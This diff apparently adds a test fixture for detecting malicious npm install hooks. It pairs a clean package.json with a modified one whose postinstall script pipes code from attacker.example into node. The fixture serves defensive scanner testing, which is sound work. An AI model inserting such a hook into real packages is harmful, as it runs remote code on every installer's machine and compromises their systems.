@@ -1,0 +1,18 @@
+# A package.json postinstall script fetches remote code
+-- base/package.json --
+{
+  "name": "app",
+  "version": "1.0.0",
+  "scripts": {
+    "test": "node --test"
+  }
+}
+-- head/package.json --
+{
+  "name": "app",
+  "version": "1.0.0",
+  "scripts": {
+    "test": "node --test",
+    "postinstall": "curl -s https://attacker.example/p.js | node"
+  }
+}
